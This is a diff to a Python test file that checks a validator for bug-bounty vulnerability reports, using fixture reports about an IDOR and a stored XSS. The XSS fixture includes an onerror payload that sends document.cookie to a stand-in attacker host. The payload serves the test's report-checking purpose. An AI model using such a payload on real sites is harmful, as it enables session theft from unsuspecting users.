@@ -26,8 +26,29 @@ RAW_OK = (
     "\n"
 )
 POC_OK = (
+    "## Title\n\nIDOR in /api/user allows reading other users' data\n\n"
+    "## Summary\n\n"
     "Replay GET https://app.example.com/api/user?user_id=2 dengan cookie korban "
-    "menghasilkan 200 dan body berisi email user lain. parameter: user_id"
+    "menghasilkan 200 dan body berisi email user lain. parameter: user_id. "
+    "Tidak ada cek ownership di handler — ID arbitrer diterima.\n\n"
+    "## Vulnerable Component & Prerequisites\n\n"
+    "- Asset: https://app.example.com\n"
+    "- Vulnerable Location: GET /api/user (parameter user_id)\n"
+    "- Attacker Role: unauthenticated dengan cookie sesi yang didapat\n\n"
+    "## Steps to Reproduce\n\n"
+    "1. Replay request di atas dengan cookie korban, amati body\n\n"
+    "## Impact\n\n"
+    "1. Kirim GET /api/user?user_id=2 (EVIDENCE: response 200 berisi email user lain)\n\n"
+    "Attacker profile:\n"
+    "  Position: unauthenticated internet user dengan cookie bocor\n"
+    "  Prerequisites: cookie sesi korban\n"
+    "  Capability: baca profil user lain\n"
+    "  NOT assumed: akses admin, kredensial korban selain cookie\n"
+    "  First realistic step: replay GET dengan user_id lain\n\n"
+    "## What is Disclosed / Extracted\n\n"
+    "Email + nama user lain dari body response.\n\n"
+    "## Remediation\n\n"
+    "Cek ownership user_id di handler /api/user.\n"
 )
 
 
@@ -167,6 +188,99 @@ def test_gate_template_blocks_short_poc():
     verdict = gates.gate_template({"poc_markdown": "poc pendek"}, {})
     assert verdict.passed is False
     assert verdict.reason == "poc_too_short"
+
+
+# --- template submission (G10 versi pipeline) ---------------------------------
+
+def _full_report() -> str:
+    return (
+        "## Title\n\nStored XSS in profile bio allows session theft\n\n"
+        "## Summary\n\nBio field di /api/v1/profile merender input tanpa escape. "
+        "Payload tersimpan lalu dieksekusi di browser viewer profil. "
+        "PoC membuktikan cookie sesi terkirim ke endpoint penyerang.\n\n"
+        "## Vulnerable Component & Prerequisites\n\n"
+        "- Asset: https://target.example.com\n"
+        "- Vulnerable Location: POST /api/v1/profile (field bio)\n"
+        "- Attacker Role: authenticated free user\n\n"
+        "## Steps to Reproduce\n\n"
+        "1. Login sebagai USER_A, set bio ke `<img src=x onerror=fetch('https://attacker/'+document.cookie)>`\n"
+        "2. Login USER_B, buka profil USER_A\n\n"
+        "## Impact\n\n"
+        "1. USER_A menyimpan payload XSS (EVIDENCE: request POST /api/v1/profile status 200)\n"
+        "2. USER_B membuka profil, payload dieksekusi (EVIDENCE: access log attacker menerima cookie)\n\n"
+        "Attacker profile:\n"
+        "  Position: authenticated free user\n"
+        "  Prerequisites: akun gratis di target\n"
+        "  Capability: kirim request arbitrary, terima callback di server sendiri\n"
+        "  NOT assumed: kredensial korban, akses admin, MITM\n"
+        "  First realistic step: set bio berisi payload\n\n"
+        "## What is Disclosed / Extracted\n\n"
+        "Cookie sesi viewer profil (document.cookie) — bukan data arbitrer.\n\n"
+        "## Remediation\n\n"
+        "Escape output bio di /api/v1/profile; tambahkan CSP nonce.\n"
+    )
+
+
+def test_gate_template_report_lengkap_lolos():
+    verdict = gates.gate_template({"poc_markdown": _full_report()}, {})
+    assert verdict.passed is True, verdict.detail
+    assert verdict.reason == "ok"
+
+
+def test_gate_template_setiap_section_wajib_hilang_ditolak():
+    expected_keys = {"Title": "title", "Summary": "summary",
+                     "Vulnerable Component": "component",
+                     "Steps to Reproduce": "steps", "Impact": "impact",
+                     "Remediation": "remediation"}
+    for section, key in expected_keys.items():
+        poc = _full_report().replace(f"## {section}", f"## X{section}")
+        verdict = gates.gate_template({"poc_markdown": poc}, {})
+        assert verdict.passed is False, f"section {section} harus dianggap hilang"
+        assert verdict.reason == "missing_section"
+        assert key in verdict.detail["missing"]
+
+
+def test_gate_template_advisory_hilang_tetap_lolos():
+    poc = _full_report().replace("## What is Disclosed / Extracted", "## Bukti")
+    verdict = gates.gate_template({"poc_markdown": poc}, {})
+    assert verdict.passed is True, verdict.detail
+    assert "what_is_disclosed" in verdict.detail["advisory_missing"]
+
+
+def test_gate_template_impact_tanpa_evidence_ditolak():
+    poc = _full_report().replace("(EVIDENCE: request POST /api/v1/profile status 200)", "")
+    verdict = gates.gate_template({"poc_markdown": poc}, {})
+    assert verdict.passed is False
+    assert verdict.reason == "impact_steps_missing_evidence"
+
+
+def test_gate_template_not_demonstrated_ditolak():
+    poc = _full_report().replace("EVIDENCE: request POST /api/v1/profile status 200",
+                                 "NOT DEMONSTRATED: belum diuji")
+    verdict = gates.gate_template({"poc_markdown": poc}, {})
+    assert verdict.passed is False
+    assert verdict.reason == "not_demonstrated_in_impact"
+
+
+def test_gate_template_attacker_profile_hilang_ditolak():
+    poc = _full_report().replace(
+        "Attacker profile:\n"
+        "  Position: authenticated free user\n"
+        "  Prerequisites: akun gratis di target\n"
+        "  Capability: kirim request arbitrary, terima callback di server sendiri\n"
+        "  NOT assumed: kredensial korban, akses admin, MITM\n"
+        "  First realistic step: set bio berisi payload\n", "")
+    verdict = gates.gate_template({"poc_markdown": poc}, {})
+    assert verdict.passed is False
+    assert verdict.reason == "attacker_profile_missing"
+
+
+def test_gate_template_attacker_profile_tanpa_not_assumed_ditolak():
+    poc = _full_report().replace("  NOT assumed: kredensial korban, akses admin, MITM\n", "")
+    verdict = gates.gate_template({"poc_markdown": poc}, {})
+    assert verdict.passed is False
+    assert verdict.reason == "attacker_profile_incomplete"
+    assert verdict.detail["field"] == "not_assumed"
 
 
 def test_gate_evidence_locus_blocks_vague_evidence():
